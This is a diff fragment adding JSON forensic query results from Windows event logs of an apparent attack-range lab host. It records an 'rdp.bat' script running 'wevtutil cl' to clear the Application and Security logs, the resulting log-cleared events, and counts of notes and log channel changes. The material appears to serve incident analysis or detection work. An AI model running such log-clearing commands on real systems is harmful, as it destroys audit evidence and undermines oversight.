+     "Shows": "wevtutil  cl Application (from: cmd.exe /c rdp.bat)"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2843,
+     "TimeCreated": "2026-04-24T09:56:51.076Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7408,
+     "Shows": "wevtutil  cl Security (from: cmd.exe /c rdp.bat)"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 977,
+     "TimeCreated": "2026-04-24T09:56:51.091Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1102,
+     "EventRecordID": 325374,
+     "Shows": "Security log cleared by EC2AMAZ-I41BETP\\Administrator"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 75,
+     "TimeCreated": "2026-04-24T10:32:36.312Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1102,
+     "EventRecordID": 325741,
+     "Shows": "Security log cleared by EC2AMAZ-I41BETP\\Administrator"
+    }
+   ]
+  },
+  "lb3-effect": {
+   "sha256": "ccb1139f758adcd3e51a2f5e79e29f040f4486320f8223723f6db451e3734dcf",
+   "rows": [
+    {
+     "Notes": 183,
+     "OtherFiles": 0,
+     "LogChannelChanges": 2030,
+     "Folders": 183,
+     "First": "2026-04-24T10:32:12.186Z",
+     "Last": "2026-04-24T10:32:35.922Z"
+    }
+   ]
+  },
+  "other-hosts": {
+   "sha256": "b7318301fefdcc56de7eb6d121e3fc5f10aeb4986bf8117354078767a0bc5cd9",
+   "rows": [
+    {
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "Events": 2316,
+     "First": "2026-04-24T09:19:51.023Z",
+     "Last": "2026-04-24T10:32:35.922Z"
+    }
+   ]
+  }
+ }
+}
